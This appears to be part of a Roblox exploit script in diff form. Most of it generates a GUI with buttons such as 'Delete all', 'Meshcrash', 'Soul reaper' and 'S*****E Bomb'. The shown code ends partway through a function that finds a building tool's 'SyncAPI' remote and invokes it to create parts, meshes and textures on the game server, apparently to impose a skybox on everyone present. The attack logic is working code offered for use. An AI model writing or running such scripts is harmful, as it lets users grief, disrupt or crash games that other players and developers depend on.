+G2L["37"]["Text"] = [[Infinite yield]];
+G2L["37"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["37"]["TextScaled"] = true;
+G2L["37"]["TextSize"] = 14;
+G2L["37"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+G2L["38"] = Instance.new("LocalScript", G2L["37"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton
+G2L["39"] = Instance.new("TextButton", G2L["29"]);
+G2L["39"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["39"]["BackgroundTransparency"] = 0.5;
+G2L["39"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["39"]["BorderSizePixel"] = 0;
+G2L["39"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["39"]["Position"] = UDim2.new(0, 0, 0.32468, 0);
+G2L["39"]["RichText"] = true;
+G2L["39"]["Size"] = UDim2.new(0, 153, 0, 30);
+G2L["39"]["Text"] = [[Polaria F3X]];
+G2L["39"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["39"]["TextScaled"] = true;
+G2L["39"]["TextSize"] = 14;
+G2L["39"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+G2L["3a"] = Instance.new("LocalScript", G2L["39"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton
+G2L["3b"] = Instance.new("TextButton", G2L["29"]);
+G2L["3b"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["3b"]["BackgroundTransparency"] = 0.5;
+G2L["3b"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["3b"]["BorderSizePixel"] = 0;
+G2L["3b"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["3b"]["Position"] = UDim2.new(0, 0, 0.32468, 0);
+G2L["3b"]["RichText"] = true;
+G2L["3b"]["Size"] = UDim2.new(0, 153, 0, 30);
+G2L["3b"]["Text"] = [[F3X Collection]];
+G2L["3b"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["3b"]["TextScaled"] = true;
+G2L["3b"]["TextSize"] = 14;
+G2L["3b"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.ScrollingFrame.TextButton.LocalScript
+G2L["3c"] = Instance.new("LocalScript", G2L["3b"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["3d"] = Instance.new("TextButton", G2L["12"]);
+G2L["3d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["3d"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["3d"]["BorderSizePixel"] = 0;
+G2L["3d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["3d"]["Position"] = UDim2.new(0.69388, 0, 0.02273, 0);
+G2L["3d"]["RichText"] = true;
+G2L["3d"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["3d"]["Text"] = [[Delete all]];
+G2L["3d"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["3d"]["TextScaled"] = true;
+G2L["3d"]["TextSize"] = 14;
+G2L["3d"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["3e"] = Instance.new("UIGradient", G2L["3d"]);
+G2L["3e"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["3f"] = Instance.new("LocalScript", G2L["3d"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["40"] = Instance.new("TextButton", G2L["12"]);
+G2L["40"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["40"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["40"]["BorderSizePixel"] = 0;
+G2L["40"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["40"]["Position"] = UDim2.new(0.69388, 0, 0.15584, 0);
+G2L["40"]["RichText"] = true;
+G2L["40"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["40"]["Text"] = [[Anchor all]];
+G2L["40"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["40"]["TextScaled"] = true;
+G2L["40"]["TextSize"] = 14;
+G2L["40"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["41"] = Instance.new("UIGradient", G2L["40"]);
+G2L["41"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["42"] = Instance.new("LocalScript", G2L["40"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["43"] = Instance.new("TextButton", G2L["12"]);
+G2L["43"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["43"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["43"]["BorderSizePixel"] = 0;
+G2L["43"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["43"]["Position"] = UDim2.new(0.69388, 0, 0.27273, 0);
+G2L["43"]["RichText"] = true;
+G2L["43"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["43"]["Text"] = [[Meshcrash]];
+G2L["43"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["43"]["TextSize"] = 14;
+G2L["43"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["44"] = Instance.new("UIGradient", G2L["43"]);
+G2L["44"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["45"] = Instance.new("LocalScript", G2L["43"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["46"] = Instance.new("TextButton", G2L["12"]);
+G2L["46"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["46"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["46"]["BorderSizePixel"] = 0;
+G2L["46"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["46"]["Position"] = UDim2.new(0.46939, 0, 0.3961, 0);
+G2L["46"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["46"]["Text"] = [[Mesh all]];
+G2L["46"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["46"]["TextScaled"] = true;
+G2L["46"]["TextSize"] = 14;
+G2L["46"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["47"] = Instance.new("UIGradient", G2L["46"]);
+G2L["47"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["48"] = Instance.new("LocalScript", G2L["46"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["49"] = Instance.new("TextButton", G2L["12"]);
+G2L["49"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["49"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["49"]["BorderSizePixel"] = 0;
+G2L["49"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["49"]["Position"] = UDim2.new(0.69388, 0, 0.3961, 0);
+G2L["49"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["49"]["Text"] = [[Neon all]];
+G2L["49"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["49"]["TextScaled"] = true;
+G2L["49"]["TextSize"] = 14;
+G2L["49"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["4a"] = Instance.new("UIGradient", G2L["49"]);
+G2L["4a"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["4b"] = Instance.new("LocalScript", G2L["49"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.UIGradient
+G2L["4c"] = Instance.new("UIGradient", G2L["12"]);
+G2L["4c"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["4d"] = Instance.new("TextButton", G2L["12"]);
+G2L["4d"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["4d"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["4d"]["BorderSizePixel"] = 0;
+G2L["4d"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["4d"]["Position"] = UDim2.new(0.46939, 0, 0.53247, 0);
+G2L["4d"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["4d"]["Text"] = [[Disco fog]];
+G2L["4d"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["4d"]["TextScaled"] = true;
+G2L["4d"]["TextSize"] = 14;
+G2L["4d"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["4e"] = Instance.new("UIGradient", G2L["4d"]);
+G2L["4e"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["4f"] = Instance.new("LocalScript", G2L["4d"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton
+G2L["50"] = Instance.new("TextButton", G2L["12"]);
+G2L["50"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["50"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["50"]["BorderSizePixel"] = 0;
+G2L["50"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["50"]["Position"] = UDim2.new(0.69388, 0, 0.53247, 0);
+G2L["50"]["Size"] = UDim2.new(0, 80, 0, 30);
+G2L["50"]["Text"] = [[Disco fog F3X]];
+G2L["50"]["TextColor3"] = Color3.fromRGB(47, 255, 89);
+G2L["50"]["TextScaled"] = true;
+G2L["50"]["TextSize"] = 14;
+G2L["50"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.UIGradient
+G2L["51"] = Instance.new("UIGradient", G2L["50"]);
+G2L["51"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+G2L["52"] = Instance.new("LocalScript", G2L["50"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer
+G2L["53"] = Instance.new("Frame", G2L["2"]);
+G2L["53"]["BackgroundColor3"] = Color3.fromRGB(26, 0, 172);
+G2L["53"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["53"]["BorderSizePixel"] = 0;
+G2L["53"]["Name"] = [[localplayer]];
+G2L["53"]["Position"] = UDim2.new(0, 0, 0.23573, 0);
+G2L["53"]["Size"] = UDim2.new(0, 390, 0, 308);
+G2L["53"]["Visible"] = false;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.UIGradient
+G2L["54"] = Instance.new("UIGradient", G2L["53"]);
+G2L["54"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(255, 255, 255)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(44, 255, 142))};
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.UIGradient
+G2L["55"] = Instance.new("UIGradient", G2L["53"]);
+G2L["55"]["Color"] = ColorSequence.new{ColorSequenceKeypoint.new(0.000, Color3.fromRGB(35, 1, 172)), ColorSequenceKeypoint.new(1.000, Color3.fromRGB(172, 0, 3))};
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["56"] = Instance.new("TextButton", G2L["53"]);
+G2L["56"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["56"]["BackgroundTransparency"] = 0.5;
+G2L["56"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["56"]["BorderSizePixel"] = 0;
+G2L["56"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["56"]["Position"] = UDim2.new(0.02802, 0, 0.02273, 0);
+G2L["56"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["56"]["Text"] = [[Chicken arms]];
+G2L["56"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["56"]["TextScaled"] = true;
+G2L["56"]["TextSize"] = 14;
+G2L["56"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["57"] = Instance.new("LocalScript", G2L["56"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["58"] = Instance.new("TextButton", G2L["53"]);
+G2L["58"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["58"]["BackgroundTransparency"] = 0.5;
+G2L["58"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["58"]["BorderSizePixel"] = 0;
+G2L["58"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["58"]["Position"] = UDim2.new(0.37496, 0, 0.02273, 0);
+G2L["58"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["58"]["Text"] = [[Head shake]];
+G2L["58"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["58"]["TextScaled"] = true;
+G2L["58"]["TextSize"] = 14;
+G2L["58"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["59"] = Instance.new("LocalScript", G2L["58"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["5a"] = Instance.new("TextButton", G2L["53"]);
+G2L["5a"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["5a"]["BackgroundTransparency"] = 0.5;
+G2L["5a"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5a"]["BorderSizePixel"] = 0;
+G2L["5a"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5a"]["Position"] = UDim2.new(0.02802, 0, 0.1526, 0);
+G2L["5a"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["5a"]["Text"] = [[Floating pad]];
+G2L["5a"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5a"]["TextScaled"] = true;
+G2L["5a"]["TextSize"] = 14;
+G2L["5a"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["5b"] = Instance.new("LocalScript", G2L["5a"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["5c"] = Instance.new("TextButton", G2L["53"]);
+G2L["5c"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["5c"]["BackgroundTransparency"] = 0.5;
+G2L["5c"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5c"]["BorderSizePixel"] = 0;
+G2L["5c"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5c"]["Position"] = UDim2.new(0.37496, 0, 0.1526, 0);
+G2L["5c"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["5c"]["Text"] = [[John Doe(needs F3X and HD Admin i think)]];
+G2L["5c"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5c"]["TextScaled"] = true;
+G2L["5c"]["TextSize"] = 14;
+G2L["5c"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["5d"] = Instance.new("LocalScript", G2L["5c"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["5e"] = Instance.new("TextButton", G2L["53"]);
+G2L["5e"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["5e"]["BackgroundTransparency"] = 0.5;
+G2L["5e"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["5e"]["BorderSizePixel"] = 0;
+G2L["5e"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["5e"]["Position"] = UDim2.new(0.7168, 0, 0.02273, 0);
+G2L["5e"]["RichText"] = true;
+G2L["5e"]["Size"] = UDim2.new(0, 99, 0, 30);
+G2L["5e"]["Text"] = [[Soul reaper(needs HD Admin i think)]];
+G2L["5e"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["5e"]["TextScaled"] = true;
+G2L["5e"]["TextSize"] = 14;
+G2L["5e"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["5f"] = Instance.new("LocalScript", G2L["5e"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["60"] = Instance.new("TextButton", G2L["53"]);
+G2L["60"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["60"]["BackgroundTransparency"] = 0.5;
+G2L["60"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["60"]["BorderSizePixel"] = 0;
+G2L["60"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["60"]["Position"] = UDim2.new(0.7168, 0, 0.1526, 0);
+G2L["60"]["Size"] = UDim2.new(0, 99, 0, 30);
+G2L["60"]["Text"] = [[Mesh disco/Disco mesh]];
+G2L["60"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["60"]["TextScaled"] = true;
+G2L["60"]["TextSize"] = 14;
+G2L["60"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["61"] = Instance.new("LocalScript", G2L["60"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["62"] = Instance.new("TextButton", G2L["53"]);
+G2L["62"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["62"]["BackgroundTransparency"] = 0.5;
+G2L["62"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["62"]["BorderSizePixel"] = 0;
+G2L["62"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["62"]["Position"] = UDim2.new(0.02802, 0, 0.29221, 0);
+G2L["62"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["62"]["Text"] = [[R6(HD)]];
+G2L["62"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["62"]["TextScaled"] = true;
+G2L["62"]["TextSize"] = 14;
+G2L["62"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["63"] = Instance.new("LocalScript", G2L["62"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["64"] = Instance.new("TextButton", G2L["53"]);
+G2L["64"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["64"]["BackgroundTransparency"] = 0.5;
+G2L["64"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["64"]["BorderSizePixel"] = 0;
+G2L["64"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["64"]["Position"] = UDim2.new(0.37418, 0, 0.29221, 0);
+G2L["64"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["64"]["Text"] = [[RE(HD)]];
+G2L["64"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["64"]["TextScaled"] = true;
+G2L["64"]["TextSize"] = 14;
+G2L["64"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["65"] = Instance.new("LocalScript", G2L["64"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["66"] = Instance.new("TextButton", G2L["53"]);
+G2L["66"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["66"]["BackgroundTransparency"] = 0.5;
+G2L["66"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["66"]["BorderSizePixel"] = 0;
+G2L["66"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["66"]["Position"] = UDim2.new(0.7152, 0, 0.29221, 0);
+G2L["66"]["Size"] = UDim2.new(0, 99, 0, 30);
+G2L["66"]["Text"] = [[R15(HD)]];
+G2L["66"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["66"]["TextScaled"] = true;
+G2L["66"]["TextSize"] = 14;
+G2L["66"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["67"] = Instance.new("LocalScript", G2L["66"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["68"] = Instance.new("TextButton", G2L["53"]);
+G2L["68"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["68"]["BackgroundTransparency"] = 0.5;
+G2L["68"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["68"]["BorderSizePixel"] = 0;
+G2L["68"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["68"]["Position"] = UDim2.new(0.02802, 0, 0.42532, 0);
+G2L["68"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["68"]["Text"] = [[S*****E Bomb]];
+G2L["68"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["68"]["TextScaled"] = true;
+G2L["68"]["TextSize"] = 14;
+G2L["68"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["69"] = Instance.new("LocalScript", G2L["68"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["6a"] = Instance.new("TextButton", G2L["53"]);
+G2L["6a"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["6a"]["BackgroundTransparency"] = 0.5;
+G2L["6a"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["6a"]["BorderSizePixel"] = 0;
+G2L["6a"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["6a"]["Position"] = UDim2.new(0.37418, 0, 0.42532, 0);
+G2L["6a"]["Size"] = UDim2.new(0, 122, 0, 30);
+G2L["6a"]["Text"] = [[S*****E Bomb V2]];
+G2L["6a"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["6a"]["TextScaled"] = true;
+G2L["6a"]["TextSize"] = 14;
+G2L["6a"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["6b"] = Instance.new("LocalScript", G2L["6a"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton
+G2L["6c"] = Instance.new("TextButton", G2L["53"]);
+G2L["6c"]["BackgroundColor3"] = Color3.fromRGB(114, 31, 117);
+G2L["6c"]["BackgroundTransparency"] = 0.5;
+G2L["6c"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
+G2L["6c"]["BorderSizePixel"] = 0;
+G2L["6c"]["FontFace"] = Font.new([[rbxasset://fonts/families/Michroma.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+G2L["6c"]["Position"] = UDim2.new(0.7152, 0, 0.42532, 0);
+G2L["6c"]["Size"] = UDim2.new(0, 99, 0, 30);
+G2L["6c"]["Text"] = [[Thomas]];
+G2L["6c"]["TextColor3"] = Color3.fromRGB(255, 255, 255);
+G2L["6c"]["TextScaled"] = true;
+G2L["6c"]["TextSize"] = 14;
+G2L["6c"]["TextWrapped"] = true;
+
+
+-- StarterGui.ScreenGui.Frame.localplayer.TextButton.LocalScript
+G2L["6d"] = Instance.new("LocalScript", G2L["6c"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.LocalScript
+G2L["6e"] = Instance.new("LocalScript", G2L["2"]);
+
+
+
+-- StarterGui.ScreenGui.Frame.main.ImageLabel.LocalScript
+local function C_16()
+local script = G2L["16"];
+	local imageLabel = script.Parent
+	
+	local textBox = imageLabel.Parent:WaitForChild("TextBox") 
+	
+	local function updateImage()
+		local inputText = textBox.Text
+		local assetId = string.match(inputText, "%d+")
+	
+		if assetId then
+			imageLabel.Image = "rbxassetid://" .. assetId
+		else
+	
+			imageLabel.Image = ""
+		end
+	end
+	textBox:GetPropertyChangedSignal("Text"):Connect(updateImage)
+	textBox.FocusLost:Connect(updateImage)
+	
+end;
+task.spawn(C_16);
+-- StarterGui.ScreenGui.Frame.main.TextButton.LocalScript
+local function C_19()
+local script = G2L["19"];
+	local button = script.Parent
+	local player = game.Players.LocalPlayer
+	
+	button.MouseButton1Click:Connect(function()
+		-- 1. Find the F3X Tool safely
+		local tool
+		local char = player.Character
+	
+		-- Check Backpack and Character
+		for i,v in pairs(player:GetDescendants()) do
+			if v.Name == "SyncAPI" then
+				tool = v.Parent
+				break
+			end
+		end
+	
+		-- Check ReplicatedStorage if not found on player
+		if not tool then
+			for i,v in pairs(game.ReplicatedStorage:GetDescendants()) do
+				if v.Name == "SyncAPI" then
+					tool = v.Parent
+					break
+				end
+			end
+		end
+	
+		-- If tool is missing, stop the script
+		if not tool then
+			warn("F3X Tool not found! Please equip it.")
+			return
+		end
+	
+		-- 2. Set up the remote endpoint
+		local remote = tool.SyncAPI.ServerEndpoint
+	
+		-- Helper function to send commands to the server
+		local function _(args)
+			pcall(function()
+				remote:InvokeServer(unpack(args))
+			end)
+		end
+	
+		-- ==========================================
+		-- F3X API FUNCTIONS
+		-- ==========================================
+		local function CreatePart(cf,parent)
+			local args = {
+				[1] = "CreatePart",
+				[2] = "Normal",
+				[3] = cf,
+				[4] = parent
+			}
+			_(args)
+		end
+	
+		local function SetName(part, stringg)
+			local args = {
+				[1] = "SetName",
+				[2] = { [1] = part },
+				[3] = stringg
+			}
+			_(args)
+		end
+	
+		local function AddMesh(part)
+			local args = {
+				[1] = "CreateMeshes",
+				[2] = { [1] = { ["Part"] = part } }
+			}
+			_(args)
+		end
+	
+		local function SetMesh(part,meshid)
+			local args = {
+				[1] = "SyncMesh",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["MeshId"] = "rbxassetid://"..meshid
+					}
+				}
+			}
+			_(args)
+		end
+	
+		local function SetTexture(part, texid)
+			local args = {
+				[1] = "SyncMesh",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["TextureId"] = "rbxassetid://"..texid
+					}
+				}
+			}
+			_(args)
+		end
+	
+		local function MeshResize(part,size)
+			local args = {
+				[1] = "SyncMesh",
+				[2] = {
+					[1] = {
+						["Part"] = part,
+						["Scale"] = size
+					}
+				}
+			}
+			_(args)
+		end
+	
+		local function SetLocked(part,boolean)
+			local args = {
+				[1] = "SetLocked",
+				[2] = { [1] = part },
+				[3] = boolean
+			}
+			_(args)
+		end
+	
+		-- ==========================================
+		-- THE SKYBOX FUNCTION
+		-- ==========================================
+		local function Sky(id)
+			if not char or not char:FindFirstChild("HumanoidRootPart") then
+				warn("Character not loaded yet!")
+				return
+			end
+	
+			local hrp = char.HumanoidRootPart
+			local e = hrp.CFrame.x
+			local f = hrp.CFrame.y
+			local g = hrp.CFrame.z
+	
+			-- Create the invisible part above your head
